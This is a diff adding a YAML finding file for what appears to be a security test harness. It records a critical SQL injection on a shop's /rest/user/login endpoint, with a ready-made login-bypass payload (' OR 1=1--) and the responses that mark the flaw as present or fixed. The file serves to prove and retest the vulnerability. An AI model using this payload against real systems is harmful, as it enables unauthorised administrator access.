@@ -1,0 +1,23 @@
+id: F-003
+title: SQL injection lets anyone log in as the administrator
+severity: Critical
+cwe: CWE-89
+
+# Read from an environment variable, so the password never ends up in this file or in the proof.
+secrets: [PASSWORD]
+
+attack:
+  name: Log in without a password
+  method: POST
+  path: /rest/user/login
+  json: {email: "' OR 1=1--", password: x}
+  vulnerable_if: {status: 200, body_contains: '"authentication"'}
+  # Optional: what the right refusal looks like. It makes the proof stronger.
+  fixed_if: {status: 401, body_contains: Invalid email or password}
+
+good_traffic:
+  - name: Log in with the right password
+    method: POST
+    path: /rest/user/login
+    json: {email: tester@example.test, password: "${PASSWORD}"}   # register this user in the shop first
+    expect: {status: 200, body_contains: '"authentication"'}
